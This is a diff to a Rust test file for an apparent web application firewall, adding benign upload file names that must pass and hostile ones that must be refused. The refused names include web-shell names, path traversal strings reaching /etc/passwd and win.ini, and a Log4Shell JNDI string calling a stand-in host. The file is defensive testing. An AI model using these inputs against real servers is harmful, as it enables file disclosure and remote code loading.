@@ -97,10 +97,23 @@ const BENIGN: &[&str] = &[
     "line one\nline two\ttabbed",
 ];
 
+/// File names every multipart spelling must pass.
+const BENIGN_FILENAMES: &[&str] = &[
+    "photo.png",
+    "my.photos.zip",
+    "graph.ph.d.pdf",
+    "about-php.txt",
+    "sess_report.pdf",
+];
+
 /// File names every multipart spelling must refuse.
 const FILENAMES: &[&str] = &[
     "shell.jsp",
     "shell.jspx",
+    "shell.php",
+    "shell.phtml",
+    "index.php5",
+    "sess_0123456789abcdefghij",
     "../../../etc/passwd",
     "..\\..\\..\\windows\\win.ini",
     "${jndi:ldap://evil.example/a}",
@@ -252,8 +265,10 @@ async fn an_attack_is_refused_in_every_encoding() {
             wrong.push(format!("benign value {i} refused in: {carrier}"));
         }
     }
-    for carrier in differing(&waf, FILE_CARRIERS, "photo.png", false) {
-        wrong.push(format!("benign file name refused in: {carrier}"));
+    for (i, name) in BENIGN_FILENAMES.iter().enumerate() {
+        for carrier in differing(&waf, FILE_CARRIERS, name, false) {
+            wrong.push(format!("benign file name {i} refused in: {carrier}"));
+        }
     }
     for (i, (class, value)) in ATTACKS.iter().enumerate() {
         let passed = differing(&waf, CARRIERS, value, true);
